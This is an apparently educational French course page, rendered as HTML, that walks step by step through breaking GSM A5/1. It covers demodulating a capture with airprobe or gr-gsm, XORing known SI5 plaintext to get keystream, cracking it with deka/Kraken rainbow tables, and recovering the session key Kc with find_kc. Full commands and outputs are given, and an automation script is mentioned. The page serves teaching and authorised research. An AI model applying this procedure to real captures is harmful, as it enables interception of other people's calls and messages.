@@ -1,0 +1,645 @@
+<!doctype html>
+<html lang="fr">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <!-- Begin Jekyll SEO tag v2.8.0 -->
+<title>Casser A5/1 — de la capture au Kc, à la main | Bastien Baranoff</title>
+<meta name="generator" content="Jekyll v3.10.0" />
+<meta property="og:title" content="Casser A5/1 — de la capture au Kc, à la main" />
+<meta name="author" content="Bastien Baranoff" />
+<meta property="og:locale" content="fr" />
+<meta name="description" content="Labo public de cybersécurité en radio logicielle : cours, projets et outils, du GSM au baseband émulé, de la cryptanalyse à la LoRa." />
+<meta property="og:description" content="Labo public de cybersécurité en radio logicielle : cours, projets et outils, du GSM au baseband émulé, de la cryptanalyse à la LoRa." />
+<link rel="canonical" href="4-A5-1-cracking.html" />
+<meta property="og:url" content="https://bbaranoff.github.io/cours/telco/4-A5-1-cracking.html" />
+<meta property="og:site_name" content="Bastien Baranoff" />
+<meta property="og:type" content="website" />
+<meta name="twitter:card" content="summary" />
+<meta property="twitter:title" content="Casser A5/1 — de la capture au Kc, à la main" />
+<meta name="twitter:site" content="@bastienbaranoff" />
+<meta name="twitter:creator" content="@bastienbaranoff" />
+<script type="application/ld+json">
+{"@context":"https://schema.org","@type":"WebPage","author":{"@type":"Person","name":"Bastien Baranoff"},"description":"Labo public de cybersécurité en radio logicielle : cours, projets et outils, du GSM au baseband émulé, de la cryptanalyse à la LoRa.","headline":"Casser A5/1 — de la capture au Kc, à la main","url":"https://bbaranoff.github.io/cours/telco/4-A5-1-cracking.html"}</script>
+<!-- End Jekyll SEO tag -->
+
+  <meta name="theme-color" content="#001300">
+  <link rel="icon" type="image/svg+xml" href="../../assets/images/favicon.svg">
+  <link rel="apple-touch-icon" href="../../assets/images/apple-touch-icon.png">
+  <link rel="stylesheet" href="../../assets/css/site.css?v=1796636920">
+  <link rel="stylesheet" href="/fonts/fonts.css">
+  <link rel="stylesheet" href="../../assets/css/c3-me.css?v=dbb1a89bdf">
+  <script>window.site = { baseurl: "/me", analyticsId: null };</script>
+  <script defer src="../../assets/js/site.js?v=1796636920"></script>
+  <script defer src="../../assets/js/consent.js?v=1796636920"></script>
+</head>
+<body>
+  <a class="skip-link" href="4-A5-1-cracking.html#content">Aller au contenu</a>
+
+  <header class="topbar">
+    <button type="button" class="nav-toggle" id="nav-toggle" aria-controls="sidebar" aria-expanded="false" aria-label="Ouvrir le menu">
+      <span></span><span></span><span></span>
+    </button>
+    <a class="topbar-title" href="../../index.html">Bastien Baranoff</a>
+  </header>
+
+  <aside class="sidebar" id="sidebar">
+    <a class="brand" href="../../index.html">
+      <svg class="brand-mark" viewBox="0 0 32 32" aria-hidden="true"><rect width="32" height="32" rx="7"/><path d="M5 20h3l2-9 3 13 3-18 3 16 2-7 2 5h4"/></svg>
+      <span class="brand-text"><strong>Bastien Baranoff</strong><small>SDR &amp; cybersécurité</small></span>
+    </a>
+    <form class="search" action="../../search.html" method="get" role="search">
+      <input type="search" name="q" placeholder="Rechercher…" aria-label="Rechercher dans le site" autocomplete="off">
+    </form>
+    <nav class="nav" aria-label="Navigation principale"><ul class="nav-list">
+  <li><a href="../../index.html">Accueil</a></li><li><a href="../../whoami.html">À propos</a></li></ul><a class="nav-caption" href="../index.html">Cours</a>
+  <ul class="nav-list"><li class="nav-group">
+          <a href="../methodes/index.html">Méthodes</a>
+          <ul class="nav-list"><li><a href="../methodes/1-Agile.html">Methodes Agiles</a></li><li><a href="../methodes/2-Agile-TP.html">TP Agile</a></li><li><a href="../methodes/3-UML.html">Introduction à l’UML</a></li><li><a href="../methodes/4-UML-TP.html">UML Travaux Pratiques</a></li><li><a href="../methodes/5-Git.html">Introduction à GIT</a></li><li><a href="../methodes/6-Git-TP.html">Git Travaux Pratiques</a></li></ul>
+        </li><li class="nav-group">
+          <a href="index.html">Télécom &amp; SDR</a>
+          <ul class="nav-list"><li><a href="1-Lab-GSM-multiPLMN.html">Lab GSM multi-opérateur — osmo_egprs</a></li><li><a href="2-QEMU-Calypso.html">Émulation du baseband Calypso — qemu-calypso</a></li><li><a href="3-GSM-etape-par-etape.html">Cours GSM — l’attachement d’un mobile, étape par étape</a></li><li><a href="4-A5-1-cracking.html" aria-current="page">Casser A5/1 — de la capture au Kc, à la main</a></li></ul>
+        </li></ul><a class="nav-caption" href="../../projects/index.html">Projets</a>
+  <ul class="nav-list"><li><a href="../../projects/0-abstract_radio.html">Abstract — Attaques sur les protocoles radio</a></li><li><a href="../../projects/cryptanalyse.html">Cryptanalyse — TEA1 &amp; DST80</a></li><li><a href="../../projects/qemu-calypso.html">QEMU-Calypso</a></li><li><a href="../../projects/radio_stuff.html">LoRa — Traqueur GPS via LoRaWAN</a></li><li><a href="../../projects/telco.html">Redirection LTE / 5G-NSA → 2G</a></li></ul><a class="nav-caption" href="../../exemples/index.html">Exemples</a>
+  <ul class="nav-list"></ul><a class="nav-caption" href="../../archives/index.html">Archives</a>
+  <ul class="nav-list"><li><a href="../../archives/To_Do.html">To Do : Build the portfolio</a></li></ul></nav>
+    
+
+
+
+
+<!--c3-refs--><style>
+a.c3-ref{display:inline-block;margin:0 .2em;padding:.02em .5em;background:#F28931;color:#031202!important;font-weight:700;
+ font-size:.85em;line-height:1.5;text-decoration:none!important;border:0!important;white-space:nowrap;font-family:"Hack",monospace}
+a.c3-ref:hover{background:#FAB93E;color:#031202!important}
+.c3-refs{display:flex;flex-wrap:wrap;align-items:center;gap:8px 10px;margin:1.2em 0 1.6em;padding:.7em .9em;border:2px solid #F28931;
+ font-family:"Hack",monospace;font-size:.85rem;line-height:1.4;text-align:left}
+.c3-refs .t{font-family:"Jersey 10","Hack",monospace;font-size:1.5rem;line-height:1;color:#F28931;letter-spacing:1px;margin-right:.3em}
+.c3-refs a{display:inline-block;padding:.2em .6em;background:#F28931;color:#031202!important;text-decoration:none!important;border:0!important;font-weight:700}
+.c3-refs a small{font-weight:400;font-size:.92em}
+.c3-refs a:hover{background:#FAB93E;color:#031202!important}
+.c3-refs.side{flex-direction:column;align-items:stretch;margin:1.2em .9em;gap:6px}
+@media print{.c3-refs,a.c3-ref{display:none!important}}
+</style><nav class="c3-refs side" aria-label="Voir aussi"><span class="t">voir aussi</span><a href="/talk/">le talk <small>— les slides du 40C3</small></a><a href="/cours/">cours SDR <small>— le SDR Blackbook</small></a><a href="/tp/">TP <small>— le banc GSM sans radio</small></a><a href="/dm/">DM <small>— casser A5/1 à la main</small></a><a href="/c54x_exe/">c54x_exe <small>— l'émulateur du DSP</small></a><a href="/qosmo/">qosmo <small>— le Calypso dans QEMU</small></a><a href="/about/">about <small>— le dossier CCC</small></a></nav><!--/c3-refs-->
+<a class="sidebar-link" href="https://github.com/bbaranoff" rel="noopener">github.com/bbaranoff</a>
+  </aside>
+  <div class="backdrop" id="backdrop" hidden></div>
+
+  <div class="page">
+    <main class="content" id="content"><div class="page-meta">
+        <nav class="breadcrumbs" aria-label="Fil d'Ariane">
+          <a href="../../index.html">Accueil</a><a href="../index.html">Cours</a><a href="index.html">Télécom &amp; SDR</a><span aria-current="page">Casser A5/1 — de la capture au Kc, à la main</span>
+        </nav><a class="edit-link" href="https://github.com/bbaranoff/bbaranoff.github.io/edit/main/cours/telco/4-A5-1-cracking.md" rel="noopener">Modifier sur GitHub</a></div><article class="prose"><h1 id="casser-a51--de-la-capture-au-kc-à-la-main">Casser A5/1 — de la capture au Kc, à la main</h1>
+
+<blockquote>
+  <p>Récupérer le <strong>Kc</strong> de session d’une communication GSM chiffrée, à partir d’une
+capture <code class="language-plaintext highlighter-rouge">.cfile</code>, par <strong>attaque à plaintext connu</strong> + <strong>tables arc-en-ciel</strong> A5/1
+(Kraken / deka). Procédure <strong>manuelle, pas à pas</strong>, avec les <strong>deux chaînes
+d’acquisition</strong> — <strong>airprobe</strong> et <strong>gr-gsm</strong> — menées en parallèle.
+Méthode : <a href="https://software-defined-radio.com">software-defined-radio.com</a> ·
+Outils : <a href="https://github.com/bbaranoff/a51_tools">github.com/bbaranoff/a51_tools</a></p>
+</blockquote>
+
+<div class="callout callout-danger">
+  <p class="callout-title">Danger</p>
+  <div class="callout-body">
+<p><strong>Cadre légal.</strong> A5/1 est le chiffrement de l’interface air 2G, cassé
+publiquement depuis 2009 (Nohl / Munaut, 27C3). Ce module est <strong>pédagogique</strong> et
+réservé à la <strong>recherche / au pentest autorisé / à la démonstration légale</strong>.
+Intercepter des communications d’autrui sans autorisation est illégal.</p>
+
+</div>
+</div>
+
+
+<div class="callout callout-tip">
+  <p class="callout-title">Astuce</p>
+  <div class="callout-body">
+<p><strong>En une phrase.</strong> On XORe un burst <strong>chiffré</strong> avec le <strong>même</strong> burst en clair
+(un System Information, prévisible) pour obtenir du <strong>keystream</strong> ; les tables
+arc-en-ciel (deka/Kraken) remontent ce keystream à l’<strong>état interne</strong> A5/1, et
+<code class="language-plaintext highlighter-rouge">find_kc</code> en tire le <strong>Kc</strong> — vérifié sur une seconde trame.</p>
+
+</div>
+</div>
+
+
+<h2 id="le-principe">Le principe</h2>
+
+<p>A5/1 est un <strong>chiffrement par flot</strong> à <strong>état interne de 64 bits</strong> (3 LFSR),
+initialisé par la clé de session <strong>Kc</strong> (dérivée du Ki de la SIM via A3/A8). Il
+chiffre bit à bit : <code class="language-plaintext highlighter-rouge">chiffré = plaintext ⊕ keystream</code>, où le keystream ne dépend que
+de <code class="language-plaintext highlighter-rouge">(Kc, numéro de trame)</code>.</p>
+
+<p>L’attaquant <strong>ne calcule jamais A5/1</strong>. Il lui faut un segment de <strong>keystream</strong>
+(≥ 64 bits sans erreur), que <strong>deka/Kraken</strong> retournent vers l’<strong>état interne</strong> par
+compromis temps-mémoire (~8 To de tables pour la couverture complète). De l’état,
+<code class="language-plaintext highlighter-rouge">find_kc</code> remonte au <strong>Kc</strong>.</p>
+
+<p>Le keystream s’obtient <strong>sans la clé</strong>, par XOR avec du <strong>plaintext connu</strong> — les
+<strong>System Information 5/6</strong> de la SACCH : contenu <strong>fixe</strong>, <strong>répété toutes les 102
+trames</strong>, et dont le LAI/cell se lit en clair sur le <strong>BCCH</strong> (jamais chiffré).</p>
+
+<div class="mermaid-wrap"><div class="mermaid">flowchart LR
+    subgraph ACQ["Acquisition (au choix)"]
+      direction TB
+      AP["airprobe"] 
+      GR["gr-gsm"]
+    end
+    ACQ --&gt; C["burst chiffré (C1/C0)"]
+    SI["SI5 en clair → GSMFramecoder"] --&gt; P["burst plaintext"]
+    C --&gt; X(("⊕"))
+    P --&gt; X
+    X --&gt; K["keystream"]
+    K --&gt; D["deka / Kraken"]
+    D --&gt; S["état interne 64 bits"]
+    S --&gt; F["find_kc (2ᵉ trame)"]
+    F --&gt; KC["Kc de session"]
+</div></div>
+
+
+<hr />
+
+<h2 id="deux-chaînes-dacquisition--airprobe--gr-gsm">Deux chaînes d’acquisition — <strong>airprobe // gr-gsm</strong></h2>
+
+<p>Les étapes 1 à 3 (démoduler, repérer le canal, sortir les bursts chiffrés)
+s’obtiennent avec <strong>l’une OU l’autre</strong> des deux chaînes. Elles produisent le <strong>même
+GSMTAP</strong> (donc la même vue Wireshark) et les <strong>mêmes bursts</strong> ; à partir de l’étape
+4, tout est commun.</p>
+
+<table>
+  <thead>
+    <tr>
+      <th> </th>
+      <th><strong>airprobe</strong></th>
+      <th><strong>gr-gsm</strong></th>
+    </tr>
+  </thead>
+  <tbody>
+    <tr>
+      <td>Base</td>
+      <td>GNU Radio 3.7 (image Docker prête)</td>
+      <td>GNU Radio 3.8+ (<code class="language-plaintext highlighter-rouge">grgsm_*</code>)</td>
+    </tr>
+    <tr>
+      <td>Démodulation</td>
+      <td><code class="language-plaintext highlighter-rouge">go_usrp2.sh &lt;cfile&gt; &lt;arfcn&gt; [canal]</code></td>
+      <td><code class="language-plaintext highlighter-rouge">grgsm_decode</code> / <code class="language-plaintext highlighter-rouge">grgsm_livemon</code></td>
+    </tr>
+    <tr>
+      <td>Sortie bursts</td>
+      <td><code class="language-plaintext highlighter-rouge">C1/C0 &lt;fn&gt; &lt;count&gt;: &lt;114 b&gt;</code></td>
+      <td><code class="language-plaintext highlighter-rouge">grgsm_decode -p</code> (même bitstring)</td>
+    </tr>
+    <tr>
+      <td>Vers Wireshark</td>
+      <td>GSMTAP → <code class="language-plaintext highlighter-rouge">lo</code></td>
+      <td>GSMTAP → <code class="language-plaintext highlighter-rouge">lo</code></td>
+    </tr>
+    <tr>
+      <td>Idéal pour</td>
+      <td>rejeu de <code class="language-plaintext highlighter-rouge">.cfile</code> historiques</td>
+      <td>live SDR + scripts modernes</td>
+    </tr>
+  </tbody>
+</table>
+
+<hr />
+
+<h2 id="lattaque-pas-à-pas">L’attaque, pas à pas</h2>
+
+<p>Cible : une capture d’appel dont on <strong>connaît le Kc d’avance</strong>
+(<code class="language-plaintext highlighter-rouge">…Kc1EF00BAB3BAC7002.cfile</code>, ARFCN 174) — pour <strong>vérifier</strong> le résultat à la fin.</p>
+
+<div class="mermaid-wrap"><div class="mermaid">sequenceDiagram
+    participant CF as .cfile
+    participant AQ as airprobe // gr-gsm
+    participant WS as Wireshark (GSMTAP)
+    participant FC as GSMFramecoder
+    participant XO as xor.py
+    participant DK as deka / Kraken :6666
+    participant FK as find_kc
+    CF-&gt;&gt;AQ: rejeu / démodulation
+    AQ-&gt;&gt;WS: GSMTAP → Immediate Assignment → SDCCH/8
+    AQ-&gt;&gt;XO: bursts chiffrés (C1/C0)
+    FC-&gt;&gt;XO: SI5 (TA=0) → 4 bursts clairs
+    Note over XO: chiffré ⊕ clair = keystream
+    XO-&gt;&gt;DK: keystream (114 b)
+    DK-&gt;&gt;FK: état "Found @ bitpos"
+    FK-&gt;&gt;FK: rejoue sur une 2ᵉ trame
+    Note over FK: *** MATCHED *** → Kc
+</div></div>
+
+
+<h3 id="1-démoduler-la-capture--gsmtap">1. Démoduler la capture → GSMTAP</h3>
+
+<p>D’abord Wireshark, qui écoute le GSMTAP sur <code class="language-plaintext highlighter-rouge">lo</code> (les deux chaînes y envoient) :</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">sudo </span>wireshark <span class="nt">-k</span> <span class="nt">-f</span> udp <span class="nt">-Y</span> gsmtap <span class="nt">-i</span> lo &amp;
+</code></pre></div></div>
+
+<p><strong>Chaîne airprobe</strong> (image Docker) :</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">sudo </span>docker run <span class="nt">-it</span> <span class="nt">--net</span> host bastienbaranoff/airprobe
+<span class="c"># dans le conteneur :</span>
+<span class="nb">cd</span> /opt/airprobe/gsm-receiver/src/python
+./go_usrp2.sh vf_call6_…_Kc1EF00BAB3BAC7002.cfile 174
+</code></pre></div></div>
+
+<p><strong>Chaîne gr-gsm</strong> (équivalent, GNU Radio 3.8+) — décode la signalisation du
+<code class="language-plaintext highlighter-rouge">.cfile</code> et pousse le GSMTAP vers Wireshark :</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>grgsm_decode <span class="nt">-c</span> vf_call6_…_Kc1EF00BAB3BAC7002.cfile <span class="se">\</span>
+             <span class="nt">-s</span> 1083333 <span class="nt">-a</span> 174 <span class="nt">-m</span> BCCH_SDCCH4 <span class="nt">-t</span> 0 <span class="nt">-v</span>
+<span class="c"># (en live sur SDR : grgsm_livemon -f 939.4M -g 40)</span>
+</code></pre></div></div>
+
+<h3 id="2-repérer-le-canal-dédié--wireshark-commun">2. Repérer le canal dédié — Wireshark (commun)</h3>
+
+<p>Ouvrir un <strong>Immediate Assignment</strong> (GSM CCCH) → <em>Channel Description</em>. Ici, le canal
+dédié est un <strong>SDCCH/8 sur TS1</strong> (<code class="language-plaintext highlighter-rouge">1S</code>) :</p>
+
+<div class="language-text highlighter-rouge"><div class="highlight"><pre class="highlight"><code>0C : TS0  combiné (FCCH + SCH + BCCH + CCCH + SDCCH/4)
+0B : TS0  FCCH + SCH + BCCH + CCCH
+1S : TS1  SDCCH/8          ← notre canal
+2T : TS2  trafic Full Rate
+</code></pre></div></div>
+
+<h3 id="3-extraire-les-bursts-chiffrés-c1c0">3. Extraire les bursts <strong>chiffrés</strong> (C1/C0)</h3>
+
+<p>On cible le canal trouvé et on sort les bursts <strong>sans la clé</strong>.</p>
+
+<p><strong>airprobe</strong> — relancer sur le canal <code class="language-plaintext highlighter-rouge">1S</code> ; la sortie donne les bursts au format
+<code class="language-plaintext highlighter-rouge">C{1,0} &lt;fn&gt; &lt;framecount&gt;: &lt;114 bits&gt;</code> :</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>./go_usrp2.sh vf_call6_…_Kc1EF00BAB3BAC7002.cfile 174 1S
+</code></pre></div></div>
+
+<p><strong>gr-gsm</strong> — <code class="language-plaintext highlighter-rouge">grgsm_decode -p</code> imprime les mêmes bursts (pas de <code class="language-plaintext highlighter-rouge">-e/-k</code>, donc
+<strong>chiffrés</strong>) :</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>grgsm_decode <span class="nt">-c</span> vf_call6_…_Kc1EF00BAB3BAC7002.cfile <span class="se">\</span>
+             <span class="nt">-s</span> 1083333 <span class="nt">-a</span> 174 <span class="nt">-m</span> SDCCH8 <span class="nt">-t</span> 1 <span class="nt">-p</span> <span class="o">&gt;</span> my.bursts
+</code></pre></div></div>
+
+<p>La SACCH <strong>répète</strong> le même SI toutes les 102 trames : on retrouve le bloc SI5,
+chiffré. On ne garde que <strong>C1</strong> (1ᵉʳ du bloc) et <strong>C0</strong> (suivants) :</p>
+
+<div class="language-text highlighter-rouge"><div class="highlight"><pre class="highlight"><code>C1 862446 1332352: 010010100010111111011010010010111000000101010000100100111111001010100111110000101001110000101110100011111000010001
+C0 862447 1332385: 011100001000110111001101011011111001010000110001101001000100000011111101000110010100011001100001100100000010101110
+C0 862448 1332418: 111010110111001011110001011101101100010000101110111000010000000101110001010100100101011010000010110110110111001011
+C0 862449 1332451: 011111110010110100001100001101110001001110100011010010111001001010111001001101000010111100101100110100000110110000
+</code></pre></div></div>
+
+<h3 id="4-récupérer-le-plaintext-connu--si5-commun">4. Récupérer le plaintext connu — SI5 (commun)</h3>
+
+<p>Le <strong>BCCH</strong> (jamais chiffré) donne le SI5/SI6. On relève les 23 octets du bloc et on
+remet le <strong>Timing Advance à 0</strong> (valeur canonique du plaintext) :</p>
+
+<div class="language-text highlighter-rouge"><div class="highlight"><pre class="highlight"><code>TA=1 : 0001030349061d9f6d1810800000000000000000000000
+TA=0 : 0000030349061d9f6d1810800000000000000000000000   ← plaintext connu
+</code></pre></div></div>
+
+<p><em>(gr-gsm : <code class="language-plaintext highlighter-rouge">grgsm_decode … -m BCCH_SDCCH4 -t 0 -v</code> affiche les System Information en
+clair.)</em></p>
+
+<h3 id="5-ré-encoder-le-plaintext-en-bursts-gsm-0503">5. Ré-encoder le plaintext en bursts (GSM 05.03)</h3>
+
+<p><code class="language-plaintext highlighter-rouge">GSMFramecoder</code> (ou <a href="https://github.com/bbaranoff/a51_tools"><code class="language-plaintext highlighter-rouge">gsmcode.py</code></a>) applique
+<strong>Fire (224,184) + tail + convolutif ½ (K=5) + entrelacement</strong> et sort les <strong>4
+bursts de 114 bits</strong> du bloc SI5 :</p>
+
+<div class="language-text highlighter-rouge"><div class="highlight"><pre class="highlight"><code>Decoding 0000030349061d9f6d1810800000000000000000000000
+Burst1: 001000000001010000100000001100100010000011000000100000000110101000000000001011010001000000110100001000101001000110
+Burst4: 110000001100100100000101000010010101000000000000000100000001010100001010000000000010100100011110000000000010101000
+</code></pre></div></div>
+
+<h3 id="6-xor-chiffré--clair--keystream">6. XOR chiffré ⊕ clair = <strong>keystream</strong></h3>
+
+<p><code class="language-plaintext highlighter-rouge">xor.py</code> (dans <code class="language-plaintext highlighter-rouge">kraken/Utilities/</code>) XORe deux bitstrings de 114 caractères :</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c1"># python xor.py &lt;burst_chiffré_114&gt; &lt;burst_clair_114&gt;
+</span><span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">114</span><span class="p">):</span>
+    <span class="n">r</span> <span class="o">+=</span> <span class="nb">chr</span><span class="p">(</span><span class="mi">48</span> <span class="o">^</span> <span class="nb">ord</span><span class="p">(</span><span class="n">a</span><span class="p">[</span><span class="n">i</span><span class="p">])</span> <span class="o">^</span> <span class="nb">ord</span><span class="p">(</span><span class="n">b</span><span class="p">[</span><span class="n">i</span><span class="p">]))</span>     <span class="c1"># 48 = '0'  → sort du '0'/'1'
+</span></code></pre></div></div>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cd</span> /mnt/kraken/Utilities
+python xor.py &lt;C0_862449&gt; &lt;Burst4&gt;
+<span class="c"># → 101111111110010000001001001111100100001110100011010110111000011110110011001101000000011000110010110100000100011000</span>
+</code></pre></div></div>
+
+<h3 id="7-cracker-le-keystream--deka--kraken">7. Cracker le keystream — deka / Kraken</h3>
+
+<p>deka (OpenCL/GPU) écoute sur le port <strong>6666</strong> :</p>
+
+<div class="language-text highlighter-rouge"><div class="highlight"><pre class="highlight"><code>$ telnet 0 6666
+crack 101111111110010000001001001111100100001110100011010110111000011110110011001101000000011000110010110100000100011000
+Cracking #1 …
+Found D5EB21665D2B8F25 @ 13 #1 (table:172)
+crack #1 took 6249 msec
+</code></pre></div></div>
+
+<p>deka retourne l’<strong>état interne</strong> (<code class="language-plaintext highlighter-rouge">D5EB21665D2B8F25</code>) et la <strong>position</strong> (<code class="language-plaintext highlighter-rouge">@ 13</code>).</p>
+
+<div class="callout callout-warning">
+  <p class="callout-title">Attention</p>
+  <div class="callout-body">
+<p><strong>Une “Found” n’est pas une preuve.</strong> Hit ~22–24 % par table (~50–60 % avec
+plusieurs jeux) : il faut souvent cracker <strong>plusieurs blocs</strong>, et un burst bruité
+donne un keystream faux → aucun hit. Seul <code class="language-plaintext highlighter-rouge">find_kc</code> <strong>confirme</strong> le Kc (étape 8).</p>
+
+</div>
+</div>
+
+
+<h3 id="8-remonter-au-kc-et-le-vérifier-find_kc">8. Remonter au Kc et le vérifier (<code class="language-plaintext highlighter-rouge">find_kc</code>)</h3>
+
+<p><code class="language-plaintext highlighter-rouge">find_kc</code> prend l’état (en <strong>décimal</strong> + suffixe <code class="language-plaintext highlighter-rouge">x</code>), la position, le <code class="language-plaintext highlighter-rouge">framecount</code>
+de la trame crackée, puis une <strong>2ᵉ trame</strong> (framecount + son keystream) pour
+<strong>valider</strong> :</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># D5EB21665D2B8F25 (hex) → 15414450873139171109 (déc) → 'x'</span>
+./find_kc 15414450873139171109x 13  1332451 1332352 <span class="se">\</span>
+  011010100011101111111010011110011010000110010000000100111001100010100111111011111000110000011010101011010001010111
+</code></pre></div></div>
+
+<div class="language-text highlighter-rouge"><div class="highlight"><pre class="highlight"><code>#### Found potential key (bits: 13)####
+Framecount is 1332451
+KC(0): b7 09 2a b2 c9 5c 86 32   mismatch
+KC(1): 1e f0 0b ab 3b ac 70 02   *** MATCHED ***
+KC(2): 9f 5b 40 35 57 b2 96 4d   mismatch
+…
+</code></pre></div></div>
+
+<p>✅ <strong><code class="language-plaintext highlighter-rouge">KC = 1E F0 0B AB 3B AC 70 02</code></strong> — exactement la clé annoncée dans le nom du
+fichier <code class="language-plaintext highlighter-rouge">…Kc1EF00BAB3BAC7002.cfile</code>. La session entière (voix, SMS) se déchiffre, et
+la <strong>signature COMP128v1</strong> se lit dans les octets de poids faible du Kc (voir
+<a href="3-GSM-etape-par-etape.html">GSM étape par étape — authentification</a>).</p>
+
+<hr />
+
+<h2 id="automatiser--a51_tools">Automatiser : <code class="language-plaintext highlighter-rouge">a51_tools</code></h2>
+<p><strong>🎥 PoC — A5/1 de bout en bout</strong></p>
+
+<iframe data-consent-src="https://www.youtube-nocookie.com/embed/GOt0Hav3Np8" title="PoC" width="560" height="315" style="width:min(560px,100%);aspect-ratio:16/9;height:auto;border:0;border-radius:10px;margin:.4rem 0" allow="accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture; web-share" allowfullscreen="" loading="lazy"></iframe>
+
+<iframe data-consent-src="https://www.youtube-nocookie.com/embed/WWdUX66lsnU" title="PoC" width="560" height="315" style="width:min(560px,100%);aspect-ratio:16/9;height:auto;border:0;border-radius:10px;margin:.4rem 0" allow="accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture; web-share" allowfullscreen="" loading="lazy"></iframe>
+
+<iframe data-consent-src="https://www.youtube-nocookie.com/embed/s13TDfBw5v4" title="PoC" width="560" height="315" style="width:min(560px,100%);aspect-ratio:16/9;height:auto;border:0;border-radius:10px;margin:.4rem 0" allow="accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture; web-share" allowfullscreen="" loading="lazy"></iframe>
+
+<hr />
+
+<p>Tout le manuel ci-dessus, de bout en bout depuis le <code class="language-plaintext highlighter-rouge">.cfile</code> (chaîne <strong>gr-gsm</strong>) :</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># deka doit tourner (paplon.py + oclvankus.py + delta_client.py, port 6666)</span>
+python3 crack_all.py slice_dl.cfile
+</code></pre></div></div>
+
+<table>
+  <thead>
+    <tr>
+      <th>fichier</th>
+      <th>rôle</th>
+    </tr>
+  </thead>
+  <tbody>
+    <tr>
+      <td><code class="language-plaintext highlighter-rouge">ciphereds.py</code></td>
+      <td>charge les bursts chiffrés, regroupés en blocs de 4</td>
+    </tr>
+    <tr>
+      <td><code class="language-plaintext highlighter-rouge">plaintexts.py</code></td>
+      <td>catalogue de plaintext connu (fill / SI5 / SI6) ré-encodé</td>
+    </tr>
+    <tr>
+      <td><code class="language-plaintext highlighter-rouge">gsmcode.py</code></td>
+      <td>codeur GSM 05.03 (validé au bit près vs <code class="language-plaintext highlighter-rouge">GSMFramecoder</code>)</td>
+    </tr>
+    <tr>
+      <td><code class="language-plaintext highlighter-rouge">crack.py</code></td>
+      <td>attaque un bloc précis : XOR → deka → find_kc</td>
+    </tr>
+    <tr>
+      <td><code class="language-plaintext highlighter-rouge">crack_all.py</code></td>
+      <td>de bout en bout depuis le <code class="language-plaintext highlighter-rouge">.cfile</code>, crack en masse + croisement</td>
+    </tr>
+  </tbody>
+</table>
+
+<p><strong>Un crack réel</strong> (<code class="language-plaintext highlighter-rouge">crack_all.py</code>) : <code class="language-plaintext highlighter-rouge">slice_dl_20260821180631.cfile</code>, ARFCN 514 @
+1 083 333 Hz, <strong>24 blocs / 53 keystreams</strong>, état <code class="language-plaintext highlighter-rouge">12434AE706D27553</code> (bitpos 25,
+count 93190) → <strong>✅ Kc = <code class="language-plaintext highlighter-rouge">9E B9 0C 45 8B D8 E0 00</code></strong>.</p>
+
+<hr />
+
+<h2 id="prérequis--tables">Prérequis &amp; tables</h2>
+
+<ul>
+  <li><strong>Tables arc-en-ciel A5/1</strong> — <a href="https://infocon.org/rainbow%20tables/A51/">infocon.org</a>
+(~8 To pour la couverture complète ; 6 tables suffisent pour s’entraîner).</li>
+  <li><strong><a href="https://github.com/ptrkrysik/gr-gsm">gr-gsm</a></strong> — <code class="language-plaintext highlighter-rouge">grgsm_decode</code>,
+<code class="language-plaintext highlighter-rouge">grgsm_livemon</code> (acquisition moderne).</li>
+  <li><strong><a href="https://github.com/joswr1ght/kraken">Kraken</a></strong> — cracker CPU + <code class="language-plaintext highlighter-rouge">Utilities/</code>
+(<code class="language-plaintext highlighter-rouge">xor.py</code>, <code class="language-plaintext highlighter-rouge">find_kc</code>).</li>
+  <li><strong>deka</strong> (<a href="https://jenda.hrach.eu/p/deka">jenda.hrach.eu/p/deka</a>) — cracker
+<strong>OpenCL</strong> (GPU), orchestré par <code class="language-plaintext highlighter-rouge">paplon.py</code> / <code class="language-plaintext highlighter-rouge">oclvankus.py</code> / <code class="language-plaintext highlighter-rouge">delta_client.py</code>.</li>
+  <li>Installation complète (LVM des index, patch Kraken, build deka, pipeline) :
+<strong><a href="https://software-defined-radio.com">software-defined-radio.com</a></strong>.</li>
+</ul>
+
+<hr />
+
+<p><em>Modules liés : <a href="2-QEMU-Calypso.html">Émulation du baseband Calypso</a> ·
+<a href="3-GSM-etape-par-etape.html">GSM étape par étape</a>. Source de la méthode :
+<a href="https://software-defined-radio.com">software-defined-radio.com</a>.</em></p>
+
+<details>
+<summary>🥚 <em>Un œuf de Pâques, pour qui lit jusqu'ici…</em></summary>
+
+<blockquote>
+<p>La documentation et les sources de <a href="https://github.com/bbaranoff/qemu-calypso"><code>qemu-calypso</code></a> +
+<a href="https://github.com/bbaranoff/osmo_egprs"><code>osmo_egprs</code></a> forment un corpus qui, un jour de comptage
+oisif, a été pesé au <code>wc</code> :</p>
+
+<table>
+<thead><tr><th></th><th>Mots</th></tr></thead>
+<tbody>
+<tr><td>La Bible (King James Version)</td><td>783 137</td></tr>
+<tr><td><strong>Corpus Calypso + osmo_egprs</strong></td><td><strong>862 028</strong></td></tr>
+</tbody>
+</table>
+
+<p>Soit <strong>110 % de la Bible, +78 891 mots</strong> — à peu près un livre de
+l'Ancien Testament d'avance, ~2 900 pages contre ~1 200. Un apocryphe entier,
+écrit en désassemblage TMS320C54x. 📖📡</p>
+
+<p><small>Astérisque d'honnêteté : c'est un décompte au <code>wc</code>, docs +
+sources confondues. La révélation n'engage que le corrélateur de FCCH.</small></p>
+</blockquote>
+
+</details>
+
